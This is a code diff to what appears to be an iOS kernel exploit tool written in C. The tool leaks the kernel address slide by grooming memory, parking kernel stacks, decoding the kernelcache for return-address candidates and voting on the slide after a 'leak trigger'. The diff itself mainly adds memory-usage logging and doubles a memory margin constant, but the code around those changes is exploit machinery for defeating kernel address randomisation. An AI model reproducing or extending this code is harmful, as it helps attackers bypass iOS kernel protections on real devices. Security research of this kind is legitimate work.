@@ -484,7 +484,7 @@ static double kstack_park(int n)
  * into the pageout scan, since iOS already keeps little memory free.
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
-#define SQ_APP_MARGIN (384ull << 20)
+#define SQ_APP_MARGIN (768ull << 20)
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
@@ -546,6 +546,9 @@ static size_t squeeze(void)
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
+	printf("[*] squeeze: %d x 16 MB held, avail %zu MB (margin %llu MB)\n",
+	       sq_n, os_proc_available_memory() >> 20,
+	       (unsigned long long)(SQ_APP_MARGIN >> 20));
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -562,6 +565,8 @@ static void squeeze_hold(void)
 		munmap(sq[--sq_n], SQ_CHUNK);
 		sq[sq_n] = NULL;
 		pthread_mutex_unlock(&sq_lock);
+		printf("[*] squeeze_hold: released, %d x 16 MB held, avail %zu MB\n",
+		       sq_n, os_proc_available_memory() >> 20);
 	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
@@ -774,6 +779,11 @@ static int kslide_main(int argc, char **argv)
 		return 2;
 	}
 	KVA_BAND = kern_base & KVA_MASK;
+	printf("[*] kernelcache %.1f MB decoded, __TEXT_EXEC 0x%llx size 0x%llx, "
+	       "%zu return-address candidates, avail %zu MB\n",
+	       (double)kc_len / 1048576.0, (unsigned long long)te_vmaddr,
+	       (unsigned long long)te_size, ra_n,
+	       os_proc_available_memory() >> 20);
 	/* main can run more than once in a process (the app's Run button) */
 	free(votes);
 	free(seen);
@@ -793,6 +803,8 @@ static int kslide_main(int argc, char **argv)
 		g_trigger_unavailable = 1;
 		return rc;
 	}
+	printf("[*] leak trigger ready, avail %zu MB\n",
+	       os_proc_available_memory() >> 20);
 
 	double t0 = now();
 	pthread_t h;
@@ -821,8 +833,10 @@ static int kslide_main(int argc, char **argv)
 		       (unsigned long long)(mem >> 20), os_proc_available_memory() >> 20);
 	}
 	size_t held = squeeze();
-	printf("[*] groom: %.2fs: %d stacks parked for %.0f ms, %zu MB held\n",
-	       now() - t0, park_n, held_s * 1000, held);
+	printf("[*] groom: %.2fs: %d stacks parked for %.0f ms, %zu MB held, "
+	       "avail %zu MB\n",
+	       now() - t0, park_n, held_s * 1000, held,
+	       os_proc_available_memory() >> 20);
 
 	double last = t0, elapsed = 0;
 	uint32_t best = 0, v1 = 0, v2 = 0;
@@ -869,10 +883,12 @@ static int kslide_main(int argc, char **argv)
 		fired = v1 >= MIN_VOTES && v1 >= 2 * v2;
 		if (fired || now() - last >= 2) {
 			printf("    %6.1fs  %llu %ss  %llu pages  %llu with a frame chain  "
-			       "best 0x%llx, %u votes to %u  (%d ticks, %d parks)\n", elapsed,
+			       "best 0x%llx, %u votes to %u  (%d ticks, %d parks, avail %zu MB)\n",
+			       elapsed,
 			       (unsigned long long)runs, leak_unit, (unsigned long long)pages,
 			       (unsigned long long)cp, (unsigned long long)best * SLIDE_ALIGN,
-			       v1, v2, g_ticks, g_parks);
+			       v1, v2, g_ticks, g_parks,
+			       os_proc_available_memory() >> 20);
 			last = now();
 		}
 	}
